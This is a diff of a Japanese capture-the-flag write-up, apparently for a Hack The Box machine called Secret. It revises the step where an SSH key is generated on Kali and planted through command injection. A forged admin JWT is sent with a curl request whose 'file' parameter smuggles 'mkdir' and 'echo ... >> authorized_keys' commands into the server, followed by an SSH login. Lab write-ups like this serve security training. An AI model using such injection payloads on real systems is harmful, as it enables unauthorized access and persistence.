@@ -206,15 +206,16 @@ $  curl  -X GET -H 'Content-Type: application/json' \
 kaliでSSH公開鍵・秘密鍵を作って、
 サーバに公開鍵を持って行って繋げる
 
-鍵を作る。
+なお、公開鍵はURLエンコードして、echoする必要がある。
 ```
 // kali
 $ ssh-keygen -t rsa -b 4096 -f secret.htb -P ''
-$ export PUBLIC_KEY=$(cat secret.htb.pub)
 
 $  curl  -X GET -H 'Content-Type: application/json' \
 -H 'auth-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoidGhlYWRtaW4iLCJlbWFpbCI6InlhbWFkYUBkYXNpdGgud29ya3MiLCJpYXQiOjE2NDI5MTk0MjV9.GkxnF5HsyfiSXvL_XoqQ0_fg5AAB7EuzGuFPKrkQ6n0' \
-'http://secret.htb:3000/api/logs?file=hoge.txt;mkdir+/home/dasith/.ssh;echo+$PUBLIC_KEY+>>+/home/dasith/.ssh/authorized_keys' | sed 's/\\n/\n/g'
+'http://secret.htb:3000/api/logs?file=hoge.txt;mkdir+/home/dasith/.ssh;echo+URLエンコードした公開鍵+>>+/home/dasith/.ssh/authorized_keys' | sed 's/\\n/\n/g'
+
+$ ssh -i secret.htb -l dasith secret.htb
 ```
 
 ## 管理者権限を取得
